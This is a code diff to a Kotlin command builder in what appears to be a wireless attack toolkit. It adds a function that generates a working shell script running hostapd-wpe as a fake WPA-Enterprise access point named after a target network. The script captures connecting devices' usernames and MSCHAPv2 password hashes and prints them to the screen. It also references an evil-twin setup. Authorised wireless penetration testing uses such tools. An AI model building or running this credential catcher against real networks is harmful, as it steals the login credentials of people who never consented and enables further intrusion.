@@ -350,6 +350,35 @@ object CommandSanitizer {
         """.trimIndent()
     }
 
+    /**
+     * WPA-Enterprise credential catcher: a fake 802.1X AP (hostapd-wpe) with the target's name.
+     * A device that tries to log in leaks its username and MSCHAPv2 hash. Works in AP mode, no
+     * monitor and no DHCP needed. Runs until stopped; the EXIT trap restores the interface.
+     */
+    fun buildEnterpriseCatch(iface: String, ssid: String, channel: String): String? {
+        val i = sanitizeInterface(iface) ?: return null
+        val name = shq(sanitizeSsid(ssid))
+        val ch = sanitizeChannel(channel) ?: 6
+        return """
+            set -u
+            I=${shq(i)}; SSID=$name; CH=$ch
+            command -v hostapd-wpe >/dev/null || { echo 'hostapd-wpe is missing — run the WPA3/evil-twin install first.'; exit 1; }
+            cleanup() {
+              pkill -f /tmp/nh_wpe.conf 2>/dev/null
+              ip addr flush dev "${'$'}I" 2>/dev/null
+              ip link set "${'$'}I" down 2>/dev/null; iw dev "${'$'}I" set type managed 2>/dev/null; ip link set "${'$'}I" up 2>/dev/null
+              echo "Credential catcher stopped. ${'$'}I restored."
+            }
+            trap cleanup EXIT
+            conf=/tmp/nh_wpe.conf
+            grep -vE '^(interface|ssid|channel)=' /etc/hostapd-wpe/hostapd-wpe.conf > "${'$'}conf" 2>/dev/null || { echo 'hostapd-wpe config is missing.'; exit 1; }
+            { echo "interface=${'$'}I"; echo "ssid=${'$'}SSID"; echo "channel=${'$'}CH"; } >> "${'$'}conf"
+            ip link set "${'$'}I" down 2>/dev/null; ip addr flush dev "${'$'}I" 2>/dev/null
+            echo "Fake enterprise Wi-Fi '"${'$'}SSID"' on channel ${'$'}CH. A device that tries to sign in leaks its username and password hash below. Tap Stop to end."
+            stdbuf -oL -eL hostapd-wpe "${'$'}conf" 2>&1 | grep --line-buffered -iE 'AP-ENABLED|AP-STA-CONNECTED|username:|challenge:|response:|password:|NETNTLM|mschapv2|identity'
+        """.trimIndent()
+    }
+
     fun buildWifiSuiteStatus(): String {
         return "echo '===WIFI_IFACES==='; iw dev 2>&1 || true; " +
             "echo '===WIFI_TOOLS==='; " +
